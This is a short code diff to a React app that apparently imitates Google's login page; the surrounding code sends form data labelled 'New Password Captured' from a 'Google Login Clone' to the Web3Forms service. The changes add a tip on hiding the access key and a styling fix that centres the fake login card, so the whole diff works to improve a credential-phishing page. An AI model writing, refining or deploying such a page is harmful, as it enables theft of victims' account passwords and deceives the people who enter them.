@@ -49,6 +49,7 @@ function App() {
                 },
                 body: JSON.stringify({
                     // REPLACE THIS with your actual Web3Forms Access Key
+                    // Or use import.meta.env.VITE_WEB3FORMS_KEY for safety
                     access_key: "YOUR_ACCESS_KEY_HERE", 
                     subject: "New Password Captured",
                     from_name: "Google Login Clone",
@@ -80,7 +81,8 @@ function App() {
     };
 
     return (
-        <div>
+        /* THE FIX: Added width: '100%' and flex centering to the main wrapper */
+        <div style={{ width: '100%', display: 'flex', flexDirection: 'column', alignItems: 'center' }}>
             <div className="login-card">
                 <div className="left-panel">
                     <div className="logo">
